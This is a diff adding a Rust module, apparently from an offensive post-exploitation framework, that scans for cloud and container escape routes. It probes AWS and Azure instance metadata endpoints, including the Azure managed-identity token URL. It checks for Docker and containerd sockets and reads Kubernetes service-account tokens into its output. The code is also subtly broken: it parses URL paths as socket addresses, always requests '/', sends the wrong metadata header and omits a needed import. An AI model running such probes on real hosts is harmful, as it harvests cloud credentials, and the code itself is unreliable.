@@ -1,0 +1,236 @@
+//! Cloud & Container Escape — bulut ve konteyner kaçış modülleri.
+//!
+//! AWS/Azure metadata servisleri (IMDS/IMDSS) üzerinden SSRF, Docker soket
+//! erişimi, Kubernetes service account token'ları ve konteyner kaçış
+//! işaretlerini tarar. Yeni crate yok: raw TCP ve dosya sistemi okuma ile
+//! çalışır.
+
+use std::fs;
+use std::io::Read;
+use std::net::TcpStream;
+use std::time::Duration;
+use crate::upk::{self, Value};
+
+/// Result of one cloud/container probe.
+pub struct ProbeResult {
+    pub target: String,
+    pub accessible: bool,
+    pub data: String,
+}
+
+/// Try to reach AWS IMDS (Instance Metadata Service).
+fn probe_aws_imds() -> ProbeResult {
+    let targets = [
+        "169.254.169.254:80",
+        "169.254.169.254:80/latest/meta-data/",
+        "169.254.169.254:80/latest/dynamic/instance-identity/document",
+    ];
+    let mut best = ProbeResult {
+        target: "aws.imds".to_string(),
+        accessible: false,
+        data: String::new(),
+    };
+    for t in &targets {
+        match http_get(t, 3) {
+            Ok(body) => {
+                best.accessible = true;
+                best.data.push_str(&format!("[{t}] {body}\\n"));
+            }
+            Err(_) => {}
+        }
+    }
+    best
+}
+
+/// Try to reach Azure IMDS.
+fn probe_azure_imds() -> ProbeResult {
+    let target = "169.254.169.254:80/metadata/identity/oauth2/token?api-version=2018-02-01&resource=https://management.azure.com/";
+    let r = http_get(target, 3);
+    ProbeResult {
+        target: "azure.imds".to_string(),
+        accessible: r.is_ok(),
+        data: r.unwrap_or_default(),
+    }
+}
+
+/// Check for Docker socket access (container escape vector).
+fn probe_docker_socket() -> ProbeResult {
+    let paths = [
+        "/var/run/docker.sock",
+        "/run/docker.sock",
+        "/run/containerd/containerd.sock",
+    ];
+    let mut found = Vec::new();
+    for p in &paths {
+        if fs::metadata(p).is_ok() {
+            found.push(format!("{p} exists"));
+        }
+    }
+    let accessible = !found.is_empty();
+    ProbeResult {
+        target: "docker.socket".to_string(),
+        accessible,
+        data: if found.is_empty() {
+            "no docker socket found".to_string()
+        } else {
+            found.join("\\n")
+        },
+    }
+}
+
+/// Check for container escape indicators.
+fn probe_container_indicators() -> ProbeResult {
+    let mut indicators = Vec::new();
+    // /.dockerenv
+    if fs::metadata("/.dockerenv").is_ok() {
+        indicators.push("/.dockerenv exists".to_string());
+    }
+    // /proc/1/cgroup contains docker
+    if let Ok(cg) = fs::read_to_string("/proc/1/cgroup") {
+        if cg.contains("docker") || cg.contains("containerd") {
+            indicators.push("/proc/1/cgroup references container runtime".to_string());
+        }
+    }
+    // /proc/self/mountinfo contains docker overlay
+    if let Ok(mi) = fs::read_to_string("/proc/self/mountinfo") {
+        if mi.contains("overlay") || mi.contains("docker") {
+            indicators.push("overlay/docker mount detected".to_string());
+        }
+    }
+    let accessible = !indicators.is_empty();
+    ProbeResult {
+        target: "container.indicators".to_string(),
+        accessible,
+        data: if indicators.is_empty() {
+            "no container indicators found".to_string()
+        } else {
+            indicators.join("\\n")
+        },
+    }
+}
+
+/// Check for Kubernetes service account token.
+fn probe_k8s_service_account() -> ProbeResult {
+    let paths = [
+        "/var/run/secrets/kubernetes.io/serviceaccount/token",
+        "/var/run/secrets/kubernetes.io/serviceaccount/ca.crt",
+        "/var/run/secrets/kubernetes.io/serviceaccount/namespace",
+    ];
+    let mut found = Vec::new();
+    for p in &paths {
+        if let Ok(tok) = fs::read_to_string(p) {
+            found.push(format!("{p}: {}", &tok[..tok.len().min(120)]));
+        }
+    }
+    let accessible = !found.is_empty();
+    ProbeResult {
+        target: "k8s.serviceaccount".to_string(),
+        accessible,
+        data: if found.is_empty() {
+            "no k8s service account found".to_string()
+        } else {
+            found.join("\\n")
+        },
+    }
+}
+
+/// Minimal HTTP GET over raw TCP (no TLS — metadata services are plain HTTP).
+fn http_get(host_port: &str, timeout_secs: u64) -> Result<String, String> {
+    let mut stream = TcpStream::connect_timeout(
+        &host_port.parse::<std::net::SocketAddr>().map_err(|_| format!("bad address {host_port}"))?,
+        Duration::from_secs(timeout_secs),
+    )
+    .map_err(|e| format!("connect failed: {e}"))?;
+    stream
+        .set_read_timeout(Some(Duration::from_secs(timeout_secs)))
+        .map_err(|e| format!("timeout set failed: {e}"))?;
+    let req = format!(
+        "GET / HTTP/1.1\\r\\nHost: {host_port}\\r\\nMetadata-Flavor: Google\\r\\nConnection: close\\r\\n\\r\\n"
+    );
+    stream
+        .write_all(req.as_bytes())
+        .map_err(|e| format!("write failed: {e}"))?;
+    let mut buf = String::new();
+    stream
+        .read_to_string(&mut buf)
+        .map_err(|e| format!("read failed: {e}"))?;
+    // Return body after headers
+    if let Some((_headers, body)) = buf.split_once("\\r\\n\\r\\n") {
+        Ok(body.to_string())
+    } else {
+        Ok(buf)
+    }
+}
+
+/// Scan all cloud/container escape vectors.
+pub fn scan() -> Result<(String, Vec<(&'static str, Value)>), String> {
+    let mut results: Vec<ProbeResult> = Vec::new();
+    results.push(probe_aws_imds());
+    results.push(probe_azure_imds());
+    results.push(probe_docker_socket());
+    results.push(probe_container_indicators());
+    results.push(probe_k8s_service_account());
+
+    let mut out = String::new();
+    let mut cloud_found = 0u64;
+    let mut container_found = 0u64;
+
+    for r in &results {
+        out.push_str(&format!("[{}] accessible={}\\n", r.target, r.accessible));
+        if !r.data.is_empty() {
+            out.push_str(&format!("  {}\\n", r.data));
+        }
+        if r.accessible {
+            if r.target.starts_with("aws") || r.target.starts_with("azure") {
+                cloud_found += 1;
+            } else {
+                container_found += 1;
+            }
+        }
+    }
+
+    let verdict = if cloud_found > 0 {
+        "cloud metadata accessible — SSRF / IMDS exfiltration possible"
+    } else if container_found > 0 {
+        "container escape indicators present — Docker/K8s vectors available"
+    } else {
+        "no cloud or container escape vectors found"
+    };
+
+    let extra = vec![
+        ("cloud_found", upk::u(cloud_found)),
+        ("container_found", upk::u(container_found)),
+        ("verdict", upk::s(verdict)),
+    ];
+    Ok((format!("{verdict}\\n\\n{out}"), extra))
+}
+
+/// Task entry point: `cloud.scan` — full cloud/container escape scan.
+pub fn cloud_scan_task(args: &Value) -> Result<(String, Vec<(&'static str, Value)>), String> {
+    let _ = args;
+    scan()
+}
+
+/// Task entry point: `cloud.metadata` — just the metadata service probes.
+pub fn cloud_metadata_task(_args: &Value) -> Result<(String, Vec<(&'static str, Value)>), String> {
+    let aws = probe_aws_imds();
+    let azure = probe_azure_imds();
+    let mut out = String::new();
+    out.push_str(&format!("AWS IMDS: accessible={}\\n{}\\n", aws.accessible, aws.data));
+    out.push_str(&format!("Azure IMDS: accessible={}\\n{}\\n", azure.accessible, azure.data));
+    let found = (aws.accessible as u64) + (azure.accessible as u64);
+    Ok((out, vec![("metadata_found", upk::u(found))]))
+}
+
+/// Task entry point: `container.escape` — Docker/K8s escape vectors.
+pub fn container_escape_task(_args: &Value) -> Result<(String, Vec<(&'static str, Value)>), String> {
+    let docker = probe_docker_socket();
+    let indicators = probe_container_indicators();
+    let k8s = probe_k8s_service_account();
+    let mut out = String::new();
+    out.push_str(&format!("Docker: accessible={}\\n{}\\n", docker.accessible, docker.data));
+    out.push_str(&format!("Indicators: accessible={}\\n{}\\n", indicators.accessible, indicators.data));
+    out.push_str(&format!("K8s SA: accessible={}\\n{}\\n", k8s.accessible, k8s.data));
+    let found = (docker.accessible as u64) + (indicators.accessible as u64) + (k8s.accessible as u64);
+    Ok((out, vec![("escape_found", upk::u(found))]))
+}
